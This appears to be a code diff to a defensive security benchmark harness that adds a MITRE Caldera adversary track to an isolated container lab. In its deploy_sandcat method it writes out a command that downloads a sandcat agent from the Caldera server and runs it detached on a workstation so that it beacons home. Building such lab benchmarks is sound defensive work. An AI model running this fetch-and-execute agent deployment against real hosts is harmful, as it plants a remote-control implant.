@@ -40,6 +40,8 @@ DOCTRINE = ROOT / "doctrine" / "principes.yaml"
 SCENARIOS = ROOT / "bench" / "scenarios.yaml"
 REAL_SCENARIOS = ROOT / "bench" / "scenarios-real.yaml"
 ENGINES = {"docker": ["docker", "compose"], "podman": ["podman", "compose"]}
+# The pinned release-only Caldera adversary (ARM-8b, ADR-010); see lab/real/caldera.
+CALDERA_ADVERSARY = "aaaa0000-0000-0000-0000-00000000cald"
 
 
 def load_yaml(path):
@@ -268,18 +270,28 @@ def _real_log_hosts():
 class RealLab:
     """Drive lab/real/compose.yaml and the host-side telemetry reader."""
 
-    def __init__(self, engine):
+    def __init__(self, engine, caldera=False):
         self.engine = ENGINES[engine]
         self.reader = None
+        # Release-only (ARM-8b, ADR-010): layer the pinned Caldera overlay and keep its
+        # profile active on every compose call, so the adversary server comes up with the
+        # terrain and stays addressable to `exec`.
+        self.caldera = caldera
 
     def _env(self):
         return {**os.environ, "LAB_UID": str(os.getuid()), "LAB_GID": str(os.getgid())}
 
+    def _files(self):
+        files = ["-f", str(compose_file.REAL_COMPOSE_FILE)]
+        if self.caldera:
+            files += ["-f", str(compose_file.REAL_CALDERA_FILE)]
+        return files
+
     def compose(self, *args, profile=False, check=True, timeout=600):
-        base = [*self.engine, "--env-file", str(env_file()),
-                "-f", str(compose_file.REAL_COMPOSE_FILE)]  # fmt: skip
-        if profile:
-            base += ["--profile", "defense"]
+        base = [*self.engine, "--env-file", str(env_file()), *self._files()]
+        for name, active in (("defense", profile), ("caldera", self.caldera)):
+            if active:
+                base += ["--profile", name]
         return subprocess.run(
             [*base, *args], cwd=REAL_LAB, env=self._env(),
             check=check, timeout=timeout, capture_output=True, text=True,
@@ -318,11 +330,68 @@ class RealLab:
             else:
                 raise RuntimeError(f"{host} sshd did not become ready in time")
 
+    def wait_caldera_ready(self, timeout_s=180.0):
+        """Wait until the Caldera REST API answers inside its own container.
+
+        Caldera has no published port and no outbound access, so readiness is probed from
+        inside with `exec` — the same channel the operation is driven through.
+        """
+        probe = "import urllib.request as u; u.urlopen('http://localhost:8888', timeout=2).read()"
+        deadline = time.time() + timeout_s
+        while time.time() < deadline:
+            if self.compose("exec", "-T", "caldera", "python3", "-c", probe,
+                            check=False).returncode == 0:  # fmt: skip
+                return
+            time.sleep(2.0)
+        raise RuntimeError("the Caldera adversary server did not become ready in time")
+
+    def deploy_sandcat(self, target="ws2", group="red"):
+        """Plant a Caldera sandcat agent on a workstation and let it beacon home.
+
+        The workstation is the compromised foothold (Caldera's post-compromise model): it
+        pulls the agent binary from the server over the internal office network — never the
+        internet — and runs it detached so the operation's abilities execute there.
+        """
+        download = (
+            "import urllib.request as u; "
+            "r=u.Request('http://caldera:8888/file/download', method='POST', "
+            "headers={'file':'sandcat.go','platform':'linux'}); "
+            "open('/tmp/sc','wb').write(u.urlopen(r).read())"
+        )
+        run = (
+            f'python3 -c "{download}" && chmod +x /tmp/sc && '
+            f"/tmp/sc -server http://caldera:8888 -group {group} -v > /tmp/sc.log 2>&1"
+        )
+        self.compose("exec", "-d", "-T", target, "sh", "-c", run)
+        # Give the agent time to register before an operation looks for it.
+        deadline = time.time() + 60.0
+        while time.time() < deadline:
+            probe = self.compose(
+                "exec", "-T", "caldera", "python3", "/caldera-driver/driver.py", "--count",
+                check=False,
+            )  # fmt: skip
+            if probe.returncode == 0 and probe.stdout.strip().isdigit() and int(probe.stdout) > 0:
+                return
+            time.sleep(2.0)
+        raise RuntimeError(f"the sandcat agent on {target} did not register with Caldera in time")
+
+    def run_caldera_operation(self, adversary_id, group="red", timeout_s=180.0):
+        """Run one pinned adversary operation and return its raw report.
+
+        The driver script is mounted into the container and talks to the server on
+        localhost; its stdout is the operation report, which `bench.caldera` reduces to
+        ground truth.
+        """
+        proc = self.compose(
+            "exec", "-T", "caldera", "python3", "/caldera-driver/driver.py",
+            adversary_id, str(int(timeout_s)), group, timeout=timeout_s + 120,
+        )  # fmt: skip
+        return json.loads(proc.stdout)
+
     def start_reader(self):
         from bench import realterrain
 
-        compose_cmd = [*self.engine, "--env-file", str(env_file()),
-                       "-f", str(compose_file.REAL_COMPOSE_FILE)]  # fmt: skip
+        compose_cmd = [*self.engine, "--env-file", str(env_file()), *self._files()]  # fmt: skip
         self.reader = realterrain.LogReader(
             hosts=_real_log_hosts(),
             log_stream=realterrain.compose_log_stream(compose_cmd, env=self._env()),
@@ -366,6 +435,8 @@ def real_reset_run(lab, seed, defense):
     # treasure would keep the first run's password and reject every later run's token.
     lab.compose("up", "-d", "--force-recreate", "--renew-anon-volumes", "--remove-orphans")
     lab.wait_services_ready()
+    if lab.caldera:
+        lab.wait_caldera_ready()
     lab.start_reader()
     if defense != "none":
         lab.compose("up", "-d", "defender", profile=True)
@@ -373,17 +444,41 @@ def real_reset_run(lab, seed, defense):
     return world
 
 
+def real_caldera_run(lab, scenario, seed):
+    """Drive one release-only Caldera operation and write its ground truth.
+
+    The sandcat agent on a workstation runs the pinned adversary against the real
+    treasure; the operation report is reduced to the same attack_step ground truth the
+    hand-written attacker emits, so the defender, metrics and scoreboard are unchanged.
+    """
+    from bench import caldera as caldera_reduce
+
+    adversary = scenario.get("adversary", CALDERA_ADVERSARY)
+    lab.deploy_sandcat(target=scenario.get("foothold", "ws2"))
+    report = lab.run_caldera_operation(adversary, timeout_s=scenario.get("timeout_s", 180))
+    steps = caldera_reduce.reduce_report(report)
+    if not steps:
+        raise RuntimeError(f"{scenario['id']} seed {seed}: the Caldera operation emitted no steps")
+    path = REAL_RUNTIME / "groundtruth" / "attacker.jsonl"
+    with path.open("w", encoding="utf-8") as fh:
+        for step in steps:
+            fh.write(json.dumps(step, sort_keys=True) + "\n")
+
+
 def real_one_run(lab, scenario, seed, defense, settle_s):
     world = real_reset_run(lab, seed, defense)
-    proc = lab.compose(
-        "exec", "-T", "attacker", "python3", f"/attacker/{scenario['script']}",
-        "--seed", str(seed), *scenario_args(scenario, world), check=False, timeout=300,
-    )  # fmt: skip
-    if proc.returncode != 0:
-        raise RuntimeError(
-            f"{scenario['id']} seed {seed} failed (rc={proc.returncode}):\n"
-            f"{proc.stdout}\n{proc.stderr}"
-        )
+    if scenario.get("driver") == "caldera":
+        real_caldera_run(lab, scenario, seed)
+    else:
+        proc = lab.compose(
+            "exec", "-T", "attacker", "python3", f"/attacker/{scenario['script']}",
+            "--seed", str(seed), *scenario_args(scenario, world), check=False, timeout=300,
+        )  # fmt: skip
+        if proc.returncode != 0:
+            raise RuntimeError(
+                f"{scenario['id']} seed {seed} failed (rc={proc.returncode}):\n"
+                f"{proc.stdout}\n{proc.stderr}"
+            )
     time.sleep(settle_s)
     lab.stop_reader()
     return metrics.compute(
@@ -396,8 +491,14 @@ def cmd_run_real(args):
     scenarios = load_yaml(REAL_SCENARIOS)["scenarios"]
     if args.scenario:
         scenarios = [s for s in scenarios if s["id"] in args.scenario]
+    elif args.adversary == "caldera":
+        # --adversary caldera asks for the release-only Caldera track specifically.
+        scenarios = [s for s in scenarios if s.get("driver") == "caldera"]
+    else:
+        # The Caldera adversary is release-only (ADR-010): never part of a default run.
+        scenarios = [s for s in scenarios if s.get("driver") != "caldera"]
 
-    lab = RealLab(args.engine)
+    lab = RealLab(args.engine, caldera=any(s.get("driver") == "caldera" for s in scenarios))
     real_prepare_runtime()
     print(f"Starting the REAL terrain ({args.engine}, {env_file().name})…", flush=True)
     compose_file.write_real()
@@ -565,6 +666,12 @@ def main(argv=None):
     run.add_argument("--baseline", help="results of the previous version")
     run.add_argument("--keep-lab", action="store_true", help="leave the lab running")
     run.add_argument("--release", action="store_true", help="include release-only (AI) scenarios")
+    run.add_argument(
+        "--adversary",
+        choices=["builtin", "caldera"],
+        default="builtin",
+        help="real terrain only: 'caldera' runs the release-only MITRE Caldera track (ADR-010)",
+    )
     run.set_defaults(func=cmd_run)
 
     sc = sub.add_parser("score", help="re-score a results file")
